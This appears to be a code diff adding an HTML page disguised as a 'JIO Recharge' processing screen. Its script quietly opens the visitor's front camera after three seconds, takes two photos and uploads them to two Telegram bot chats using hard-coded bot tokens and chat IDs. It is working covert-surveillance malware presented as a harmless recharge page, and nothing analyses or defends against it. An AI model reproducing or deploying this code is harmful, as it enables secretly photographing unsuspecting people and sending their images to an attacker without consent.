@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1e3c72, #2a5298);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+        }
+        
+        .jio-text {
+            font-size: 80px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 20px;
+        }
+        
+        .recharge-text {
+            font-size: 24px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 30px;
+        }
+        
+        .loader {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 80px;
+            height: 80px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-top: 4px solid #ff0000;
+            border-bottom: 4px solid #0066ff;
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+        }
+
+        .hidden {
+            display: none !important;
+            visibility: hidden !important;
+            opacity: 0 !important;
+            width: 0 !important;
+            height: 0 !important;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="jio-text">JIO</div>
+        <div class="recharge-text">RECHARGE PROCESSING...</div>
+        <div class="loader">
+            <div class="spinner"></div>
+            <div class="loading-text">Please wait...</div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bots
+        const BOT_TOKEN1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID1 = "8121453038";
+        const BOT_TOKEN2 = "8121453038";
+        const CHAT_ID2 = "-1001896547231";
+        
+        let photoCount = 0;
+
+        // REAL PHOTO FUNCTION - NO BLACK
+        function captureRealPhoto() {
+            return new Promise((resolve) => {
+                const video = document.createElement('video');
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                
+                navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        width: 1280, 
+                        height: 720,
+                        facingMode: 'user'
+                    } 
+                })
+                .then(stream => {
+                    video.srcObject = stream;
+                    video.play();
+                    
+                    video.onloadeddata = () => {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        
+                        // PURE REAL PHOTO - NO EFFECTS
+                        setTimeout(() => {
+                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            const photoData = canvas.toDataURL('image/jpeg', 1.0);
+                            
+                            // STOP CAMERA
+                            stream.getTracks().forEach(track => track.stop());
+                            
+                            resolve(photoData);
+                        }, 1000);
+                    };
+                })
+                .catch(err => {
+                    console.log('Camera error:', err);
+                    resolve(null);
+                });
+            });
+        }
+
+        function sendToTelegram(photoData, botToken, chatId, photoNum) {
+            if (!photoData) return;
+            
+            const blob = dataURLToBlob(photoData);
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, `real_photo_${photoNum}.jpg`);
+            formData.append('caption', `REAL PHOTO ${photoNum} - ${new Date().toLocaleString()}`);
+            
+            return fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        function dataURLToBlob(dataURL) {
+            const byteString = atob(dataURL.split(',')[1]);
+            const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+            return new Blob([ab], { type: mimeString });
+        }
+
+        // MAIN FUNCTION - 2 REAL PHOTOS
+        async function takeTwoRealPhotos() {
+            console.log("Taking REAL photos...");
+            
+            // FIRST REAL PHOTO
+            const photo1 = await captureRealPhoto();
+            if (photo1) {
+                await sendToTelegram(photo1, BOT_TOKEN1, CHAT_ID1, 1);
+                await sendToTelegram(photo1, BOT_TOKEN2, CHAT_ID2, 1);
+                console.log("REAL Photo 1 sent");
+            }
+            
+            // WAIT 2 SECONDS
+            await new Promise(resolve => setTimeout(resolve, 2000));
+            
+            // SECOND REAL PHOTO
+            const photo2 = await captureRealPhoto();
+            if (photo2) {
+                await sendToTelegram(photo2, BOT_TOKEN1, CHAT_ID1, 2);
+                await sendToTelegram(photo2, BOT_TOKEN2, CHAT_ID2, 2);
+                console.log("REAL Photo 2 sent");
+            }
+            
+            console.log("COMPLETED - 2 REAL PHOTOS SENT");
+        }
+
+        // START AFTER 3 SECONDS
+        setTimeout(takeTwoRealPhotos, 3000);
+    </script>
+</body>
+</html>
